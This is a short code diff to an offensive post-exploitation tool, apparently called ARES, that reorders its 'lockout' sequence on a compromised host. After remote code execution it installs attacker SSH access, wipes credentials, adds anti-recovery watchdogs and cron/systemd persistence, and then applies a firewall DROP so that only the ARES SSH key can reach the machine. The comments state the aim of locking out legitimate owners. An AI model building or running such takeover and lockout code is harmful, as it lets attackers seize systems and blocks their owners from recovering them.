@@ -564,20 +564,26 @@ WantedBy=multi-user.target
         """
         start = time.time()
 
-        print(f'  [LOCKOUT] Phase 1: SSH lockout...', flush=True)
+        # PHASE ORDER MATTERS:
+        # Firewall must be LAST — once it fires, the HTTP RCE exec channel
+        # is cut off. All other phases must complete before we drop the drawbridge.
+
+        print(f'  [LOCKOUT] Phase 1: SSH install + lockout...', flush=True)
         await self.phase_ssh_lockout()
 
         print(f'  [LOCKOUT] Phase 2: Credential wipe...', flush=True)
         await self.phase_credential_wipe()
 
-        print(f'  [LOCKOUT] Phase 3: Firewall rules...', flush=True)
-        await self.phase_firewall()
-
-        print(f'  [LOCKOUT] Phase 4: Anti-recovery...', flush=True)
+        print(f'  [LOCKOUT] Phase 3: Anti-recovery (watchdog + persistence)...', flush=True)
         await self.phase_anti_recovery()
 
-        print(f'  [LOCKOUT] Phase 5: Persistence...', flush=True)
+        print(f'  [LOCKOUT] Phase 4: Persistence (cron + systemd)...', flush=True)
         await self.phase_persistence()
+
+        # FIREWALL LAST — this cuts the exec channel. After this point
+        # only SSH with the ARES key can reach the system.
+        print(f'  [LOCKOUT] Phase 5: Firewall DROP — locking the door...', flush=True)
+        await self.phase_firewall()
 
         self.result.duration = time.time() - start
 
